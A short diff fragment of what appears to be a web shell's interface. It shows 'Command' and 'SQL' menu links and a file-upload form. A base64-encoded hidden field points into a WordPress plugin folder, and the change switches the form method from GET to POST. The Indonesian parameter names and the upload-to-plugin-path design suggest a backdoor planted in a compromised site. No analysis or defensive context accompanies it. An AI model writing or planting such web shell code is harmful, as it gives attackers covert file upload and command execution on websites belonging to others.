@@ -181,7 +181,7 @@ table td div
 <a href="javascript:">Command</a><br>
 <a href="javascript:">SQL</a><br>
 
-<form method="GET" enctype="multipart/form-data">
+<form method="POST" enctype="multipart/form-data">
 	<input type="hidden" name="awal" value="upl_file">
 	<input type="hidden" name="berkas" value="L3Zhci93d3cvaWNwcmVzcy93cC1jb250ZW50L3BsdWdpbnMvcGVuY2ktc2hvcnRjb2Rlcy9tY2UvanMv">
 	<input type="file" name="ufile">
